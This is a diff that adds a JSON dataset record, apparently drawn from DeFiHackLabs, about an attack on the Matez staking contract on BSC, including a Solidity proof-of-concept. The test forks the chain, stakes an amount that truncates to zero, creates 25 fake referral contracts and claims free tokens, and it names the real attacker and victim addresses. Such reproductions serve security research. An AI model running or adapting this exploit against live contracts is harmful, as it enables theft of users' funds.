@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20241101_matez",
+  "slug": "matez_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Matez",
+  "attack_date": "2024-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x326FB70eF9e70f8f4c38CFbfaF39F960A5C252fa#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : 80k USD\n// Attacker : https://bscscan.com/address/0xd4f04374385341da7333b82b230cd223143c4d62\n// Attack Contract : https://bscscan.com/address/0x0aD02ce1b8EB978FD8dc4abeC5bf92Dfa81Ed705\n// Vulnerable Contract : https://bscscan.com/address/0x326FB70eF9e70f8f4c38CFbfaF39F960A5C252fa\n// Attack Tx : https://bscscan.com/tx/0x840b0dc64dbb91e8aba524f67189f639a0bc94ee9256c57d79083bb3fd46ec91\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x326FB70eF9e70f8f4c38CFbfaF39F960A5C252fa#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1859830885966905670\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant MATEZ_STAKING_PROG = 0x326FB70eF9e70f8f4c38CFbfaF39F960A5C252fa;\naddress constant MATEZ_TOKEN = 0x010C0D77055A26D09bb474EF8d81975F55bd8Fc9;\n\ncontract Matez is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 44222632 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = MATEZ_TOKEN;\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n\n        // due to the integer truncation problem, the following number will be truncated to 0,\n        // This flaw allowed the attacker to transfer a zero amount of tokens while \n        // being recognized by the contract as having staked a large amount. \n        uint256 amount = 340282366920938463463374607431768211456;\n        IMatez matez = IMatez(MATEZ_STAKING_PROG);\n\n        // register current contract\n        address sponsor = 0x80d93e9451A6830e9A531f15CCa42Cb0357D511f;\n        matez.register(sponsor);\n        matez.stake(amount);\n\n        // create enough referrals to enable claim\n        for (uint256 i = 0; i < 25; i++) {\n            new AttackContract(address(this), amount);\n        }\n\n        // claim free MATEZ token and sell it later\n        IMatez(MATEZ_STAKING_PROG).claim(uint40(3), uint40(1), 0);\n\n        // keep repeat this process to get more MATEZ token for free\n    }\n}\n\ncontract AttackContract {\n    constructor(address sponsor, uint256 amount) {\n        IMatez matez = IMatez(MATEZ_STAKING_PROG);\n        matez.register(sponsor);\n        matez.stake(amount);\n    }\n}\n\ninterface IMatez {\n    function register(address _sponsor) external;\n    function stake(uint256 amnt) external;\n    function claim(uint40 typ, uint40 pkgid, uint256 amount) external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-11/Matez_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1859830885966905670"
+    ]
+  }
+}
